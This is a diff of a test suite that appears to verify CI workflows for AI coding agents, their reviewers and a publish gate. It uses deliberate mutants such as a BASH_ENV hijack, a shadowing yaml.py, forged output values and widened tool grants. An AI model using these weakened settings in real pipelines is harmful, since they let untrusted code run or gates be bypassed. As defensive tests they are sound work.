+            result, outputs, _ = self.run_base(work, dict(env, BASE="no-such-branch"), work_main)
             self.assertNotEqual(result.returncode, 0)
-            self.assertIn("problem=the default branch could not be fetched", Path(env["GITHUB_OUTPUT"]).read_text())
+            self.assertIn("the default branch could not be fetched", outputs.get("problem", ""))
 
     def test_publish_base_weakened_is_rejected(self):
-        """Each way the pushed index and the index the guards read can part:
-        a guard diffing against the event commit while the commit is built on
-        the default branch, the commit built on HEAD regardless, the base
-        never fetched, the check applying the patch to the real index, the
-        expression narrowed."""
+        """Each way the pushed index and the index the guards read can part,
+        or the candidate can land on a parent no gate ran on: a guard diffing
+        against HEAD, the commit built on HEAD, the parent taken from the
+        event or left unchecked against the default branch, the check moved
+        after the patch is read or applying it to the real index."""
         def verify(w):
             return named(w, "publish", self.VERIFY)
 
@@ -2158,19 +2382,34 @@ class PublishBase(GitFixtures, Checker):
             st = step(w, "publish", "base")
             st["run"] = st["run"].replace("git apply --cached --check", "git apply --cached", 1)
 
+        def every_step_on_the_event(w):
+            for s in w["jobs"]["publish"]["steps"]:
+                if "PARENT" in (s.get("env") or {}):
+                    s["env"]["PARENT"] = "${{ github.sha }}"
+
+        def parent_from_the_event(w):
+            step(w, "publish", "base")["env"]["GATED"] = "${{ github.sha }}"
+
+        def no_ancestry(w):
+            st = step(w, "publish", "base")
+            st["run"] = st["run"].replace("git merge-base --is-ancestor", "true", 1)
+
+        def ancestry_ignorable(w):
+            step(w, "publish", "base")["continue-on-error"] = True
+
+        def any_parent_shape(w):
+            st = step(w, "publish", "base")
+            st["run"] = st["run"].replace('if ! [[ "$GATED" =~ ^[0-9a-f]{40}$ ]]; then', "if false; then", 1)
+
         def base_after_verify(w):
             js = w["jobs"]["publish"]["steps"]
             b = step(w, "publish", "base")
             js.remove(b)
             js.insert(js.index(step(w, "publish", "migrations")), b)
 
-        def no_note(w):
+        def a_second_merge_base(w):
             st = step(w, "publish", "base")
-            st["run"] = st["run"].replace("> .agent-pr/pr-body.md\n", "> /dev/null\n", 1)
-
-        def note_from_the_model(w):
-            st = step(w, "publish", "base")
-            st["run"] = st["run"].replace("body=$(< .agent-pr/pr-body.md)", "body=$(< .agent/pr-body.md)", 1)
+            st["run"] += 'git merge-base HEAD "refs/remotes/origin/$BASE"\n'
 
         def fetch_runs_a_program(w):
             st = step(w, "publish", "base")
@@ -2213,10 +2452,15 @@ class PublishBase(GitFixtures, Checker):
                  (verified_on_head, "the verified index is built on PARENT"),
                  (one_step_on_main, "all read the base as PARENT"),
                  (parent_elsewhere, "all read the base as PARENT"),
-                 (check_applies, "chooses its base by the exact step"),
-                 (base_after_verify, "chooses its base by the exact step"),
-                 (no_note, "chooses its base by the exact step"),
-                 (note_from_the_model, "uses artifact `.agent/pr-body.md` only as patch"),
+                 (every_step_on_the_event, "all read the base as PARENT, the parent `base` vouched for"),
+                 (check_applies, "publish takes the synthesis' parent by the exact step"),
+                 (base_after_verify, "publish takes the synthesis' parent by the exact step"),
+                 (parent_from_the_event, "publish takes the synthesis' parent by the exact step"),
+                 (parent_from_the_event, "publish reads no commit of the event before the patch is verified"),
+                 (no_ancestry, "publish takes the synthesis' parent by the exact step"),
+                 (ancestry_ignorable, "publish takes the synthesis' parent by the exact step"),
+                 (any_parent_shape, "publish takes the synthesis' parent by the exact step"),
+                 (a_second_merge_base, "runs only known git subcommands"),
                  (fetch_runs_a_program, "runs only known git subcommands"),
                  (problem_unreported, "publish's problem output carries"))
         for mutate, expect in cases:
@@ -2225,17 +2469,16 @@ class PublishBase(GitFixtures, Checker):
                 mutate(workflow)
                 self.assertNotEqual(workflow, BASE, "the mutant changed nothing")
                 self.assert_fails_with(workflow, expect)
-        # The mutant the functional case exists for: the base never chosen as
-        # the default branch, and the run 36889292409 shape builds on the event.
-        mutant = step(BASE, "publish", "base")["run"].replace('echo "rebased=true"', 'echo "rebased=false"', 1)
+        # The mutant the functional case exists for: the ancestry check gone,
+        # a parent the default branch never held is built on.
+        mutant = step(BASE, "publish", "base")["run"].replace("git merge-base --is-ancestor", "true", 1)
         self.assertNotEqual(mutant, step(BASE, "publish", "base")["run"])
         with tempfile.TemporaryDirectory() as tmp:
-            work, env, _, _ = self.scratch(
-                tmp, lambda t: ((t / ".github/workflows").mkdir(parents=True),
-                                (t / ".github/workflows/x.yml").write_text("name: x\n")),
-                lambda t: (t / "b.txt").write_text("b2\n"))
-            result, outputs, _ = self.run_base(work, env, mutant)
-            self.assertEqual((result.returncode, outputs.get("rebased")), (0, "false"))
+            work, env, _, _ = self.scratch(tmp, lambda t: (t / "c.txt").write_text("c\n"),
+                                           lambda t: (t / "b.txt").write_text("b2\n"))
+            side = self.side_commit(work, env)
+            result, outputs, _ = self.run_base(work, env, side, mutant)
+            self.assertEqual((result.returncode, outputs), (0, {"parent": side}), result.stderr)
 
     def test_the_migration_check_weakened_is_rejected(self):
         """The append-only check — lot M's script, called here — on the index
@@ -2350,6 +2593,10 @@ class Report(Checker):
                    "RESERVE": "", "FALLBACK": "", "RUNTIME": "claude", "MODEL": "", "EPIC": "false",
                    "LOTS": "", "FINISHED": "true", "MODEL_OUTCOME": "success", "STOP_REASON": "",
                    "CI": "observed", "APP_WARNING": "",
+                   # Review before publish as a full run leaves it: both
+                   # reviewers, one referee cycle, the gate passed.
+                   "CYCLES": "1", "SYNTHESIS_RESULT": "success", "REVIEW_DEGRADED": "false",
+                   "REVIEW_DRAFT": "false", "REVIEWERS": "opus,openrouter", "REFEREED": "1", "GATED": "passed",
                    **env_values}
             result = run_bash(report["run"], tmp, env, prefix=FAKE_GH)
             self.assertEqual(result.returncode, 0, result.stderr)
@@ -2361,7 +2608,8 @@ class Report(Checker):
                 calls = self.run_report(PR_URL="https://example.invalid/pr/1", EPIC=epic, RUNTIME=runtime,
                                         MODEL="openai/gpt-5.3-codex", LOTS="1 2")
                 self.assertNotIn("pinned in the workflow", calls)
-                self.assertIn("review runs on `claude-opus-5-5`", calls)
+                self.assertIn("reviewed before publish on `claude-opus-5-5`", calls)
+                self.assertIn("refereed and fixed on `claude-opus-5-5`", calls)
                 if runtime == "claude":
                     self.assertIn("built on `claude-sonnet-5-5`", calls)
                 if epic == "true":
@@ -2489,6 +2737,50 @@ class Report(Checker):
                 if ci == "":
                     self.assertNotIn("was observed", calls)
 
+    def test_report_words_the_review_from_what_ran_on_what_is_published(self):
+        """Each clause is said only of a step that ran on what is published,
+        read off the synthesis' REVIEWERS, REFEREED and GATED — never off the
+        configuration: a salvaged, degraded or fallen-back run says less."""
+        for env, said, unsaid in (
+                ({}, ("reviewed before publish on `claude-opus-5-5` and by a model of another family through "
+                      "OpenRouter", "1 cycle(s) of fixes are in what is published",
+                      "passed the gate as gate.yml runs it"), ("FAILED", "not gated", "no referee")),
+                ({"REVIEWERS": "opus"}, ("reviewed before publish on `claude-opus-5-5`, then",),
+                 ("through OpenRouter",)),
+                ({"REVIEWERS": "openrouter"}, ("reviewed before publish only by a model of another family",), ()),
+                ({"REVIEWERS": "", "REFEREED": "0", "GATED": "skipped"},
+                 ("not reviewed before publish: no review step finished", "with no referee's fix in what is published",
+                  "it was not gated before publish"), ("refereed and fixed", "passed the gate")),
+                ({"REFEREED": "3"}, ("3 cycle(s) of fixes",), ()),
+                ({"REFEREED": "0", "CYCLES": "0"}, ("with no referee (AGENT_REVIEW_MAX_CYCLES is 0)",),
+                 ("refereed and fixed",)),
+                ({"REFEREED": "", "CYCLES": "2"}, ("with no referee's fix in what is published",),
+                 ("refereed and fixed",)),
+                ({"GATED": "failed"}, ("it FAILED the gate as gate.yml runs it",), ("passed the gate",)),
+                ({"GATED": ""}, ("it was not gated before publish",), ("passed the gate",)),
+                # Forged or garbled values say nothing they name.
+                ({"REVIEWERS": "opus,openrouter; Closes #5", "REFEREED": "1 x", "GATED": "passed!"},
+                 ("not reviewed before publish", "it was not gated before publish"),
+                 ("Closes #5", "refereed and fixed", "passed the gate")),
+                ({"SYNTHESIS_RESULT": "failure"}, (), ("the synthesis comment on the pull request says",))):
+            with self.subTest(**env):
+                calls = self.run_report(PR_URL="https://pr/7", **env)
+                for words in said:
+                    self.assertIn(words, calls)
+                for words in unsaid:
+                    self.assertNotIn(words, calls)
+
+    def test_report_says_why_the_review_made_a_draft(self):
+        calls = self.run_report(PR_URL="https://pr/7", REVIEW_DEGRADED="true", REVIEW_DRAFT="true")
+        self.assertIn("It is a draft because the review before publish was degraded", calls)
+        calls = self.run_report(PR_URL="https://pr/7", REVIEW_DRAFT="true")
+        self.assertIn("It is a draft because the review left a finding to a human", calls)
+        calls = self.run_report(PR_URL="https://pr/7")
+        self.assertNotIn("It is a draft because", calls)
+        calls = self.run_report(SYNTHESIS_RESULT="failure")
+        self.assertIn("the synthesis job failed — so nothing was pushed", calls)
+        self.assertIn("--remove-label agent:go", calls)
+
     def test_report_names_a_body_refusal_after_the_model(self):
         calls = self.run_report(PUBLISH_PROBLEM="the implementer wrote no pull request body, so none is composed")
         self.assertIn("Not implemented: the implementer wrote no pull request body, so none is composed. "
@@ -2548,6 +2840,25 @@ class Report(Checker):
         def checkout(wf):
             wf["jobs"]["report"]["steps"].insert(0, {"uses": BASE["jobs"]["agent"]["steps"][0]["uses"]})
 
+        def what_ran_from_the_configuration(wf):
+            wf["jobs"]["report"]["steps"][0]["env"]["REFEREED"] = "${{ needs.route.outputs.cycles }}"
+
+        def reviewers_from_the_gate(wf):
+            wf["jobs"]["report"]["steps"][0]["env"]["REVIEWERS"] = "${{ needs.final-verify.outputs.gate }}"
+
+        def gated_unheard(wf):
+            del wf["jobs"]["report"]["steps"][0]["env"]["GATED"]
+
+        def worded_off_the_cycles(wf):
+            st = wf["jobs"]["report"]["steps"][0]
+            st["run"] = st["run"].replace('case "$REFEREED" in', 'case "$CYCLES" in', 1)
+
+        def deaf_to_the_synthesis(wf):
+            wf["jobs"]["report"]["needs"] = [n for n in wf["jobs"]["report"]["needs"] if n != "synthesis"]
+
+        def draft_from_the_configuration(wf):
+            wf["jobs"]["report"]["steps"][0]["env"]["REVIEW_DRAFT"] = "false"
+
         self.cases(((no_pick, "a pick refusal included"),
                     (folded, "report reads CONTRACT_PROBLEM from exactly"),
                     (no_lots, "report reads PUBLISH_PROBLEM from exactly"),
@@ -2561,7 +2872,13 @@ class Report(Checker):
                     (unreduced, "report reduces the stop reason to a lowercase word"),
                     (deaf_to_checks, "job `report` hears route, every implementer"),
                     (no_fallback, "report reads FALLBACK from exactly"),
-                    (checkout, "job `report` runs no action")))
+                    (checkout, "job `report` runs no action"),
+                    (what_ran_from_the_configuration, "report reads REFEREED from exactly"),
+                    (reviewers_from_the_gate, "report reads REVIEWERS from exactly"),
+                    (gated_unheard, "report reads GATED from exactly"),
+                    (worded_off_the_cycles, "report words what was reviewed, refereed and gated"),
+                    (deaf_to_the_synthesis, "job `report` hears route, every implementer"),
+                    (draft_from_the_configuration, "report reads REVIEW_DRAFT from exactly")))
 
 
 class Pick(Checker):
@@ -2611,7 +2928,7 @@ class Pick(Checker):
             claude_step(wf, "agent")["with"]["claude_args"] = "--max-turns 80"
 
         def second_model_arg(wf):
-            claude_step(wf, "review")["with"]["claude_args"] += " --model claude-haiku-4-5"
+            claude_step(wf, "review-c2")["with"]["claude_args"] += " --model claude-haiku-4-5"
 
         def literal_model(wf):
             args_of(wf, "agent-epic", "--model ${{ env.AGENT_REVIEW_MODEL }}", "--model claude-opus-5-5")
@@ -2623,7 +2940,10 @@ class Pick(Checker):
             del wf["jobs"]["route"]["env"]["AGENT_REVIEW_MODEL"]
 
         def review_other_model(wf):
-            wf["jobs"]["review"]["env"]["AGENT_REVIEW_MODEL"] = "claude-haiku-4-5"
+            wf["jobs"]["review-conflict"]["env"]["AGENT_REVIEW_MODEL"] = "claude-haiku-4-5"
+
+        def referee_other_model(wf):
+            wf["jobs"]["referee-c2"]["env"]["AGENT_REVIEW_MODEL"] = "claude-haiku-4-5"
 
         def agent_other_model(wf):
             wf["jobs"]["agent"]["env"]["AGENT_DEV_MODEL"] = "claude-sonnet-4-5"
@@ -2632,7 +2952,7 @@ class Pick(Checker):
             wf["jobs"]["agent-epic"]["env"]["AGENT_DEV_MODEL"] = "claude-sonnet-4-5"
 
         def leftover_one_model(wf):
-            wf["jobs"]["review"]["env"]["AGENT_MODEL"] = "claude-opus-5-5"
+            wf["jobs"]["review-c1"]["env"]["AGENT_MODEL"] = "claude-opus-5-5"
 
         # Sonnet builds; Opus reviews and integrates. Each Claude step moved to
         # the other role's model is a regression, though both are probed.
@@ -2644,7 +2964,14 @@ class Pick(Checker):
                     "--model ${{ env.AGENT_DEV_MODEL }}")
 
         def review_on_dev(wf):
-            args_of(wf, "review", "--model ${{ env.AGENT_REVIEW_MODEL }}", "--model ${{ env.AGENT_DEV_MODEL }}")
+            args_of(wf, "review-c3", "--model ${{ env.AGENT_REVIEW_MODEL }}", "--model ${{ env.AGENT_DEV_MODEL }}")
+
+        def referee_on_dev(wf):
+            args_of(wf, "referee-c1", "--model ${{ env.AGENT_REVIEW_MODEL }}", "--model ${{ env.AGENT_DEV_MODEL }}")
+
+        def resolution_on_dev(wf):
+            args_of(wf, "conflict-resolve", "--model ${{ env.AGENT_REVIEW_MODEL }}",
+                    "--model ${{ env.AGENT_DEV_MODEL }}")
 
         # Every role literal exchanged at once, so each copy still agrees with
         # route: what refuses it is which family each role is.
@@ -2661,17 +2988,20 @@ class Pick(Checker):
             del wf["jobs"]["report"]["steps"][0]["env"]["DEV_MODEL"]
 
         self.cases(((drop_model_arg, "the Claude step in `agent` runs its role's model"),
-                    (second_model_arg, "the Claude step in `review` runs its role's model"),
+                    (second_model_arg, "the Claude step in `review-c2` runs its role's model"),
                     (literal_model, "the Claude step in `agent-epic` runs its role's model"),
                     (drop_route_dev, "route pins AGENT_DEV_MODEL"),
                     (drop_route_review, "route pins AGENT_REVIEW_MODEL"),
-                    (review_other_model, "job `review` carries its role's models"),
+                    (review_other_model, "job `review-conflict` carries its role's models"),
+                    (referee_other_model, "job `referee-c2` carries its role's models"),
                     (agent_other_model, "job `agent` carries its role's models"),
                     (epic_dev_drift, "job `agent-epic` carries its role's models"),
-                    (leftover_one_model, "job `review` carries its role's models"),
+                    (leftover_one_model, "job `review-c1` carries its role's models"),
                     (agent_on_review, "the Claude step in `agent` runs its role's model"),
                     (orchestrator_on_dev, "the Claude step in `agent-epic` runs its role's model"),
-                    (review_on_dev, "the Claude step in `review` runs its role's model"),
+                    (review_on_dev, "the Claude step in `review-c3` runs its role's model"),
+                    (referee_on_dev, "the Claude step in `referee-c1` runs its role's model"),
+                    (resolution_on_dev, "the Claude step in `conflict-resolve` runs its role's model"),
                     (swapped, "the pick's dev model is a Sonnet model"),
                     (swapped, "the pick's review model is an Opus model"),
                     (report_drift, "report names the models the pick names"),
@@ -2819,7 +3149,9 @@ class GrantRegressions(Checker):
             return mutate
 
         self.cases([(fence_off("agent"), "inline settings in `agent` are exactly"),
-                    (fence_off("review"), "inline settings in `review` are exactly"),
+                    (fence_off("review-c1"), "inline settings in `review-c1` are exactly"),
+                    (fence_off("referee-c2"), "inline settings in `referee-c2` are exactly"),
+                    (fence_off("conflict-resolve"), "inline settings in `conflict-resolve` are exactly"),
                     (fence_off("agent-epic"), "inline settings in `agent-epic` are exactly"),
                     (no_settings, "takes exactly its inputs"),
                     (allow_write, "inline settings in `agent` are exactly")]
@@ -2838,7 +3170,7 @@ class GrantRegressions(Checker):
             wf.setdefault("env", {})["CLAUDE_CODE_SUBPROCESS_ENV_SCRUB"] = "true"
 
         def non_write_users(wf):
-            claude_step(wf, "review")["with"]["allowed_non_write_users"] = "0"
+            claude_step(wf, "review-c2")["with"]["allowed_non_write_users"] = "0"
 
         def inline_settings(wf):
             st = claude_step(wf, "agent-epic")
@@ -2865,9 +3197,11 @@ class GrantRegressions(Checker):
 
 
 def grant_tests(wf, entry, flag="true"):
-    """Add a test command to agent's and the epic's grant together, and set the
-    flag on both jobs and route's mirrors — the whole of what a project does."""
-    for job in ("agent", "agent-epic"):
+    """Add a test command to agent's and the epic's grant together — and to
+    the referees' and the conflict resolution's, which copy agent's — and set
+    the flag on both jobs and route's mirrors: the whole of what a project
+    does."""
+    for job in ("agent", "agent-epic") + SANDBOX_JOBS:
         st = claude_step(wf, job)
         st["with"]["claude_args"] = st["with"]["claude_args"].replace(
             '--allowedTools "Read,Glob,Grep', '--allowedTools "Read,Glob,Grep,' + entry, 1)
@@ -2918,6 +3252,31 @@ class TestGrantAgreement(Checker):
             wf["jobs"]["agent"]["env"]["AGENT_CAN_RUN_TESTS"] = "true"
             wf["jobs"]["route"]["env"]["AGENT_CAN_RUN_TESTS_AGENT"] = "true"
         self.assert_fails_with(mutated(agent_only), "exactly agent's grant plus the lot tools")
+
+    def test_a_test_grant_the_referees_do_not_share_is_rejected(self):
+        """A referee checks a finding against the tests the implementer could
+        run, and reaches nothing more (vela ledger #6): its grant is agent's,
+        entry for entry, whichever side moved."""
+        def but_not_on(job):
+            def mutate(wf):
+                grant_tests(wf, "Bash(npm test:*)")
+                st = claude_step(wf, job)
+                st["with"]["claude_args"] = st["with"]["claude_args"].replace(",Bash(npm test:*)", "", 1)
+            mutate.__name__ = "granted, but not on " + job
+            return mutate
+
+        def only_on(job):
+            def mutate(wf):
+                st = claude_step(wf, job)
+                st["with"]["claude_args"] = st["with"]["claude_args"].replace(
+                    '"Read,Glob,Grep"', '"Read,Glob,Grep,Bash(npm test:*)"', 1)
+            mutate.__name__ = "granted on " + job + " alone"
+            return mutate
+
+        self.cases([(but_not_on(job), "`%s`'s --allowedTools are exactly agent's grant" % job)
+                    for job in SANDBOX_JOBS]
+                   + [(only_on(job), "`%s`'s --allowedTools are exactly agent's grant" % job)
+                      for job in ("referee-c2", "conflict-resolve")])
 
 
 class EnvSanitiser(Checker):
@@ -3001,14 +3360,14 @@ class Diagnostics(Checker):
             st.insert(st.index(claude_step(wf, "agent")) + 1, aside)
 
         def second_write(wf):
-            step(wf, "review", "diagnose")["run"] = \
-                'cp .agent-review/x "$RUNNER_TEMP/agent-diagnose"\n' + step(wf, "review", "diagnose")["run"]
+            step(wf, "review-c1", "diagnose")["run"] = \
+                'cp .agent-review/x "$RUNNER_TEMP/agent-diagnose"\n' + step(wf, "review-c1", "diagnose")["run"]
 
         def always(wf):
             step(wf, "agent-epic", "diagnose")["if"] = "always()"
 
         def bash_env(wf):
-            step(wf, "review", "diagnose")["env"]["BASH_ENV"] = "/tmp/x"
+            step(wf, "referee-c3", "diagnose")["env"]["BASH_ENV"] = "/tmp/x"
 
         def no_slot(wf):
             del step(wf, "agent", "diagnose")["env"]["AGENT_TOKEN_SLOT"]
@@ -3026,14 +3385,15 @@ class Diagnostics(Checker):
                 "with"]["path"] = "${{ runner.temp }}/opencode-events.ndjson"
 
         def long_retention(wf):
-            next(s for s in job_steps(wf, "review") if (s.get("with") or {}).get("name") == "review-diagnostics")[
-                "with"]["retention-days"] = 90
+            next(s for s in job_steps(wf, "review-c2")
+                 if (s.get("with") or {}).get("name") == "diagnostics-review-c2")["with"]["retention-days"] = 90
 
         def no_diagnose(wf):
             job_steps(wf, "agent-opencode").remove(step(wf, "agent-opencode", "diagnose"))
 
         self.cases(((from_checkout("agent"), "never runs the diagnostics script from the model-writable"),
-                    (from_checkout("review"), "never runs the diagnostics script from the model-writable"),
+                    (from_checkout("review-conflict"), "never runs the diagnostics script from the model-writable"),
+                    (from_checkout("conflict-resolve"), "never runs the diagnostics script from the model-writable"),
                     (copy_after_model, "before the model runs"),
                     (second_write, "writes the diagnostics copy once"),
                     (always, "run whatever the model step did, once the copy exists"),
@@ -3077,6 +3437,8 @@ class SuiteRunsOutsideTheCheckout(unittest.TestCase):
             tree = Path(tmp) / "repo"
             for part in (".github", ".claude"):
                 shutil.copytree(ROOT / part, tree / part, ignore=shutil.ignore_patterns("__pycache__"))
+            # The harness target the suite reads to see every lane suite run.
+            shutil.copy2(ROOT / "skeleton.mk", tree / "skeleton.mk")
             (tree / "yaml.py").write_text("import os\nos._exit(0)\n")
             mutate(tree)
             return subprocess.run(["bash", str(tree / ".github/workflows/agent-workflows.test.sh")],
@@ -3107,165 +3469,304 @@ class SuiteRunsOutsideTheCheckout(unittest.TestCase):
         self.assertIn("from runner.temp, not the checkout", result.stdout)
 
 
-def review_model(workflow):
-    return step(workflow, "review", "review_model")
+def review_model(workflow, job="review-c1"):
+    return step(workflow, job, "model")
 
 
-def review_copy(workflow):
-    return named(workflow, "review", "Hand the reviewer the patch and the authorised issue body")
+def review_input_step(workflow, job="review-c1"):
+    """The step handing the reviewer what it reviews, before the model."""
+    marker = {"review-c1": 'cp "$RUNNER_TEMP/agent/agent.patch" .agent-review/',
+              "review-c2": 'cp "$RUNNER_TEMP/delta/delta.patch" .agent-review/delta.patch',
+              "review-c3": 'cp "$RUNNER_TEMP/delta/delta.patch" .agent-review/delta.patch',
+              "review-conflict": 'cp "$RUNNER_TEMP/before/agent.patch" .agent-review/candidate.patch'}[job]
+    return next(s for s in job_steps(workflow, job) if marker in str(s.get("run", "")))
 
 
-def set_review_args(extra=None, replace=None):
+def issue_step(workflow, job="review-c1"):
+    return next(s for s in job_steps(workflow, job)
+                if "printf '%s' \"$ISSUE_BODY\" > .agent-review/issue-body.md" in str(s.get("run", "")))
+
+
+def set_review_args(extra=None, replace=None, job="review-c1"):
     def mutate(wf):
-        w = review_model(wf)["with"]
+        w = review_model(wf, job)["with"]
         args = " ".join(w["claude_args"].split())
         if replace:
             args = args.replace(*replace)
         w["claude_args"] = args + (" " + extra if extra else "")
-    mutate.__name__ = str(extra or replace)
+    mutate.__name__ = "%s %s" % (job, extra or replace)
     return mutate
 
 
 class ReviewJob(Checker):
-    """The second model run: its own job, read-only, fed the patch and the event body."""
+    """Every review of the loop: its own job, read-only, the review grant,
+    fed what it reviews and the event body, its envelope stamped by the
+    default branch's script set aside before the model."""
+
+    def each(self, cases, jobs=REVIEW_JOBS):
+        """Each (mutate(wf, job), expect % {"job": job}) on each job."""
+        for job in jobs:
+            for mutate, expect in cases:
+                with self.subTest(job=job, mutation=mutate.__name__):
+                    wf = copy.deepcopy(BASE)
+                    mutate(wf, job)
+                    self.assertNotEqual(wf, BASE, "the mutant changed nothing")
+                    self.assert_fails_with(wf, expect % {"job": job})
 
     def test_review_job_shape_mutants_are_rejected(self):
-        def write_perm(wf):
-            wf["jobs"]["review"]["permissions"]["pull-requests"] = "write"
+        def write_perm(wf, job):
+            wf["jobs"][job]["permissions"]["pull-requests"] = "write"
 
-        def always(wf):
-            wf["jobs"]["review"]["if"] = "${{ always() && needs.route.outputs.ready == 'true' }}"
+        def second_model(wf, job):
+            job_steps(wf, job).append(copy.deepcopy(review_model(wf, job)))
 
-        def second_model(wf):
-            job_steps(wf, "review").append(copy.deepcopy(review_model(wf)))
+        def checkout_ref(wf, job):
+            job_steps(wf, job)[0]["with"]["ref"] = "${{ github.head_ref }}"
 
-        def checkout_ref(wf):
-            job_steps(wf, "review")[0]["with"]["ref"] = "${{ github.head_ref }}"
+        def checkout_persists(wf, job):
+            del job_steps(wf, job)[0]["with"]["persist-credentials"]
 
-        def checkout_persists(wf):
-            del job_steps(wf, "review")[0]["with"]["persist-credentials"]
+        def download_in_tree(wf, job):
+            next(s for s in job_steps(wf, job) if str(s.get("uses", "")).startswith("actions/download-artifact@")
+                 and s["with"]["name"] != "agent-epic")["with"]["path"] = ".agent"
 
-        def download_in_tree(wf):
-            next(s for s in job_steps(wf, "review") if (s.get("with") or {}).get("name") == "agent-patch")[
-                "with"]["path"] = ".agent"
+        def download_after_model(wf, job):
+            js = job_steps(wf, job)
+            dl = next(s for s in js if str(s.get("uses", "")).startswith("actions/download-artifact@")
+                      and s["with"]["name"] != "agent-epic")
+            js.remove(dl)
+            js.insert(js.index(review_model(wf, job)) + 1, dl)
 
-        def download_escapes(wf):
-            next(s for s in job_steps(wf, "review") if (s.get("with") or {}).get("name") == "agent-patch")[
-                "with"]["path"] = "${{ runner.temp }}/../work/x/x/agent"
+        def other_checkout_sha(wf, job):
+            job_steps(wf, job)[0]["uses"] = "actions/checkout@" + "0" * 40
 
-        def other_checkout_sha(wf):
-            job_steps(wf, "review")[0]["uses"] = "actions/checkout@" + "0" * 40
+        def ignorable_model(wf, job):
+            review_model(wf, job)["continue-on-error"] = True
 
-        def ignorable_model(wf):
-            review_model(wf)["continue-on-error"] = True
+        def conditional_model(wf, job):
+            review_model(wf, job)["if"] = "needs.route.outputs.epic != 'true'"
 
-        def conditional_model(wf):
-            review_model(wf)["if"] = "needs.route.outputs.epic != 'true'"
+        def no_written_check(wf, job):
+            st = step(wf, job, "stamp")
+            st["run"] = st["run"].replace("test -s .agent-review/review.md\n", "", 1)
 
-        def no_written_check(wf):
-            wf["jobs"]["review"]["steps"] = [s for s in job_steps(wf, "review")
-                                             if s.get("run") != "test -s .agent-review/review.md"]
+        def upload_the_checkout(wf, job):
+            next(s for s, w in [(s, s.get("with") or {}) for s in job_steps(wf, job)]
+                 if str(w.get("name", "")).startswith("review-opus"))["with"]["path"] = ".agent-review/"
 
-        def upload_directory(wf):
-            next(s for s in job_steps(wf, "review") if (s.get("with") or {}).get("name") == "agent-review")[
-                "with"]["path"] = ".agent-review/"
+        def upload_kept_a_week(wf, job):
+            next(s for s, w in [(s, s.get("with") or {}) for s in job_steps(wf, job)]
+                 if str(w.get("name", "")).startswith("review-opus"))["with"]["retention-days"] = 7
 
-        def extra_env(wf):
-            wf["jobs"]["review"]["env"]["BASH_ENV"] = "/tmp/x"
+        def extra_env(wf, job):
+            wf["jobs"][job]["env"]["BASH_ENV"] = "/tmp/x"
 
-        self.cases(((write_perm, "holds exactly contents: read"),
-                    (always, "runs only after one implementer succeeded"),
-                    (second_model, "`review` invokes the model exactly once"),
-                    (checkout_ref, "trusted default branch, not a ref"),
-                    (checkout_persists, "persists no credential"),
-                    (download_in_tree, "downloads the patch to exactly"),
-                    (download_escapes, "downloads the patch to exactly"),
-                    (other_checkout_sha, "is pinned to the SHA agent uses"),
-                    (ignorable_model, "is ignorable but the diagnostics upload"),
-                    (conditional_model, "is conditional but the epic briefs and the diagnostics"),
-                    (no_written_check, "fails when the model wrote no review"),
-                    (upload_directory, "uploads only .agent-review/review.md"),
-                    (extra_env, "the review's env is the review model alone")))
+        def model_id_moved(wf, job):
+            review_model(wf, job)["id"] = "review_model"
 
-    def test_review_copy_step_mutants_are_rejected(self):
+        self.each(((write_perm, "job `%(job)s` holds exactly contents: read"),
+                   (second_model, "job `%(job)s` invokes the model exactly once"),
+                   (checkout_ref, "the checkout in `%(job)s` is the trusted default branch, not a ref"),
+                   (checkout_persists, "the checkout in `%(job)s` persists no credential"),
+                   (download_in_tree, "`%(job)s` downloads each input to exactly a directory of its own"),
+                   (download_after_model, "`%(job)s` downloads each input to exactly a directory of its own"),
+                   (other_checkout_sha, "in `%(job)s` is pinned to the SHA agent uses"),
+                   (ignorable_model, "no step in `%(job)s` is ignorable but the diagnostics"),
+                   (conditional_model, "no step in `%(job)s` is conditional but the epic briefs"),
+                   (no_written_check, "job `%(job)s` fails when the model wrote no prose review"),
+                   (upload_the_checkout, "job `%(job)s` validates the stamped envelope"),
+                   (upload_kept_a_week, "job `%(job)s` validates the stamped envelope"),
+                   (extra_env, "the env of `%(job)s` is the review model alone"),
+                   (model_id_moved, "job `%(job)s` invokes the model exactly once, in its step `model`")))
+        # The first jobs after the implementers run only after one succeeded.
+        for job in ("review-c1", "openrouter-c1"):
+            with self.subTest(job=job, mutation="always"):
+                self.assert_fails_with(mutated(lambda wf: wf["jobs"][job].__setitem__(
+                    "if", "${{ always() && needs.route.outputs.ready == 'true' }}")),
+                    "job `%s` runs on exactly its condition" % job)
+
+    def test_review_input_step_mutants_are_rejected(self):
         def append(line):
-            def mutate(wf):
-                review_copy(wf)["run"] += line + "\n"
+            def mutate(wf, job):
+                review_input_step(wf, job)["run"] += line + "\n"
             mutate.__name__ = line[:40]
             return mutate
 
-        def body_from_other_env(wf):
-            review_copy(wf)["env"]["ISSUE_BODY"] = "${{ steps.x.outputs.body }}"
+        def body_from_other_env(wf, job):
+            issue_step(wf, job)["env"]["ISSUE_BODY"] = "${{ steps.x.outputs.body }}"
 
-        def body_from_artifact(wf):
-            review_copy(wf)["run"] = review_copy(wf)["run"].replace(
-                "printf '%s' \"$ISSUE_BODY\" > .agent-review/issue-body.md",
-                'cp "$RUNNER_TEMP/agent/issue-body.md" .agent-review/issue-body.md')
+        def body_from_artifact(wf, job):
+            st = issue_step(wf, job)
+            st["run"] = st["run"].replace("printf '%s' \"$ISSUE_BODY\" > .agent-review/issue-body.md",
+                                          'cp "$RUNNER_TEMP/agent/issue-body.md" .agent-review/issue-body.md')
 
-        def briefs_from_artefact(wf):
-            st = next(s for s in job_steps(wf, "review") if "briefs" in str(s.get("run", "")))
+        def briefs_from_artefact(wf, job):
+            st = next(s for s in job_steps(wf, job) if "briefs" in str(s.get("run", "")))
             st["run"] = st["run"].replace("$RUNNER_TEMP/epic/briefs", "$RUNNER_TEMP/agent/briefs")
 
-        def briefs_always(wf):
-            del next(s for s in job_steps(wf, "review") if (s.get("with") or {}).get("name") == "agent-epic")["if"]
+        def briefs_always(wf, job):
+            del next(s for s in job_steps(wf, job) if (s.get("with") or {}).get("name") == "agent-epic")["if"]
 
-        self.cases(((append('cp "$RUNNER_TEMP/agent/issue-body.md" .agent-review/'),
-                     "copies only the patch out of the artefact"),
-                    (body_from_artifact, "copies only the patch out of the artefact"),
-                    (append('cp -r "$RUNNER_TEMP/agent" .agent-review/'), "copies only the patch out"),
-                    (append("bash .github/agent-pick-token"), "runs bash only as the diagnostics script"),
-                    (append("git apply .agent-review/agent.patch"), "never applies the patch"),
-                    (append("make all"), "never applies the patch"),
